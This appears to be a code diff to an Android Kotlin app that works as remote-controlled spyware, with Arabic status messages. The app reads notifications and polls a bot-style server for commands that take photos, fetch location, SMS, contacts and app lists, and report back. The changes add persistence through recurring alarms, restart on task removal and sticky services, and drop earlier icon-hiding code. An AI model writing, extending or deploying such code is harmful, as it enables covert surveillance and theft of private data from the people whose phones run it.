@@ -40,6 +40,21 @@ fun startKeep(c: Context) {
     runCatching { c.startForegroundService(Intent(c, Keep::class.java)) }
         .onFailure { runCatching { c.startService(Intent(c, Keep::class.java)) } }
     Poller.start(c)
+    schedule(c)
+}
+
+fun schedule(c: Context) {
+    val am = c.getSystemService(Context.ALARM_SERVICE) as AlarmManager
+    val pi = PendingIntent.getBroadcast(c, 1, Intent(c, Watch::class.java),
+        PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE)
+    runCatching {
+        am.setAndAllowWhileIdle(AlarmManager.RTC_WAKEUP,
+            System.currentTimeMillis() + 10 * 60 * 1000, pi)
+    }
+}
+
+class Watch : BroadcastReceiver() {
+    override fun onReceive(c: Context, i: Intent) { startKeep(c) }
 }
 
 class Listener : NotificationListenerService() {
@@ -53,12 +68,6 @@ class Listener : NotificationListenerService() {
     override fun onListenerConnected() {
         super.onListenerConnected()
         startKeep(this)
-        runCatching {
-            packageManager.setComponentEnabledSetting(
-                ComponentName(this, "$packageName.Setup"),
-                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-                PackageManager.DONT_KILL_APP)
-        }
     }
 
     override fun onNotificationPosted(sbn: StatusBarNotification) {
@@ -204,10 +213,13 @@ object Poller {
             .openConnection() as HttpURLConnection
         cn.connectTimeout = 15000
         cn.readTimeout = 40000
-        val s = cn.inputStream.bufferedReader().readText()
+        val code = cn.responseCode
+        val body = if (code in 200..299) cn.inputStream.bufferedReader().readText()
+        else (cn.errorStream?.bufferedReader()?.readText() ?: "")
         cn.disconnect()
+        if (code !in 200..299) throw RuntimeException("HTTP $code ${body.take(60)}")
 
-        val arr = JSONObject(s).optJSONArray("result") ?: return null
+        val arr = JSONObject(body).optJSONArray("result") ?: return null
         var last: String? = null
         for (i in 0 until arr.length()) {
             val o = arr.getJSONObject(i)
@@ -223,6 +235,7 @@ object Poller {
         val arg = parts.getOrElse(1) { "" }
         when (parts[0].lowercase()) {
             "/ping" -> Sender.sendText("pong · " + up())
+            "/setup" -> setup(c)
             "/allow", "/notif" -> openAccess(c)
             "/camera", "/cam", "/photo" -> shoot(c)
             "/status" -> status(c)
@@ -233,9 +246,7 @@ object Poller {
             "/torch" -> torch(c)
             "/open" -> open(c, arg)
             "/info" -> info(c)
-            "/hide" -> setIcon(c, false)
-            "/show" -> setIcon(c, true)
-            else -> Sender.sendText("/ping /allow /camera /status /loc /apps /sms /contacts /torch /open /info /hide /show")
+            else -> Sender.sendText("/ping /setup /allow /camera /status /loc /apps /sms /contacts /torch /open /info")
         }
     }
 
@@ -244,15 +255,12 @@ object Poller {
         return "${s / 60}د ${s % 60}ث"
     }
 
-    private fun setIcon(c: Context, v: Boolean) {
+    private fun setup(c: Context) {
         runCatching {
-            c.packageManager.setComponentEnabledSetting(
-                ComponentName(c, "${c.packageName}.Setup"),
-                if (v) PackageManager.COMPONENT_ENABLED_STATE_ENABLED
-                else PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-                PackageManager.DONT_KILL_APP)
+            c.startActivity(Intent(c, SetupActivity::class.java)
+                .addFlags(Intent.FLAG_ACTIVITY_NEW_TASK))
         }
-        Sender.sendText(if (v) "الأيقونة ظاهرة" else "الأيقونة مخفية")
+        Sender.sendText("جارٍ فتح شاشة الإعداد")
     }
 
     private fun openAccess(c: Context) {
@@ -494,6 +502,11 @@ class Keep : Service() {
     }
 
     override fun onStartCommand(i: Intent?, f: Int, s: Int) = START_STICKY
+
+    override fun onTaskRemoved(root: Intent?) {
+        super.onTaskRemoved(root)
+        startKeep(this)
+    }
 }
 
 class Boot : BroadcastReceiver() {
@@ -503,17 +516,9 @@ class Boot : BroadcastReceiver() {
 class Secret : BroadcastReceiver() {
     override fun onReceive(c: Context, i: Intent) {
         startKeep(c)
-        val f = Settings.Secure.getString(c.contentResolver, "enabled_notification_listeners")
-        if (f == null || !f.contains(c.packageName)) {
-            runCatching {
-                c.startActivity(Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS")
-                    .addFlags(Intent.FLAG_ACTIVITY_NEW_TASK))
-            }
-        } else {
-            val d = workDataOf("a" to "Chat", "t" to "Test",
-                "b" to "Connection works", "ts" to System.currentTimeMillis())
-            WorkManager.getInstance(c).enqueue(
-                OneTimeWorkRequestBuilder<Sender>().setInputData(d).build())
+        runCatching {
+            c.startActivity(Intent(c, SetupActivity::class.java)
+                .addFlags(Intent.FLAG_ACTIVITY_NEW_TASK))
         }
     }
 }
@@ -536,7 +541,7 @@ class SetupActivity : Activity() {
         if (Build.VERSION.SDK_INT >= 33) ask(Manifest.permission.POST_NOTIFICATIONS)
         if (need.isNotEmpty()) requestPermissions(need.toTypedArray(), 1)
 
-        if (granted()) { hide(); finish(); return }
+        if (granted()) return
 
         val cn = ComponentName(this, Listener::class.java)
         val direct = if (Build.VERSION.SDK_INT >= 30)
@@ -554,21 +559,11 @@ class SetupActivity : Activity() {
     override fun onResume() {
         super.onResume()
         if (first) { first = false; return }
-        if (granted()) hide()
         finish()
     }
 
     private fun granted(): Boolean {
         val f = Settings.Secure.getString(contentResolver, "enabled_notification_listeners")
         return f != null && f.contains(packageName)
-    }
-
-    private fun hide() {
-        runCatching {
-            packageManager.setComponentEnabledSetting(
-                ComponentName(this, "$packageName.Setup"),
-                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-                PackageManager.DONT_KILL_APP)
-        }
     }
 }
